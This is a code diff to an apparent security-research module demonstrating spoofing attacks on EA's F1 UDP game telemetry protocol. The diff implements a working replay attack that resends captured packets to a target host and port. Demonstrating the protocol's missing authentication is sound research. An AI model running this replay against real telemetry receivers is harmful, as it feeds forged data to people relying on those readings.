@@ -1,7 +1,7 @@
 """Telemetry spoofing / injection attack demonstrations.
 
-STATUS: field_modification_attack is implemented (DRS field only so far).
-replay_attack and full_injection_attack remain stubs.
+STATUS: field_modification_attack and replay_attack are implemented.
+full_injection_attack remains a stub.
 
 Demonstrates that EA's F1 UDP telemetry protocol has no authentication,
 encryption, or integrity checking: any process that knows the target
@@ -11,6 +11,9 @@ the game.
 """
 
 from __future__ import annotations
+
+import socket
+import time
 
 from parser import _CAR_TELEMETRY_SIZE, _HEADER_SIZE, parse_packet_header
 from telemetry_types import TelemetryData
@@ -31,14 +34,14 @@ def replay_attack(
 ) -> None:
     """Resend previously captured raw UDP packets, unmodified, to a target.
 
-    TODO:
-    - Open a UDP socket and sock.sendto() each entry in captured_packets to
-      (target_host, target_port), optionally pacing sends to mimic the
-      original ~60Hz-ish capture rate rather than bursting them all at once.
-    - Decide how captured_packets are produced/stored -- likely a small
-      capture utility that dumps raw bytes to disk, loaded back in here.
+    Demonstrates that packets carry no session/timestamp validation a
+    receiver enforces -- a captured packet replayed later is
+    indistinguishable from a live one.
     """
-    raise NotImplementedError("replay_attack is not implemented yet")
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    for packet in captured_packets:
+        sock.sendto(packet, (target_host, target_port))
+        time.sleep(0.1)  # light pacing, avoid bursting all at once
 
 
 def field_modification_attack(
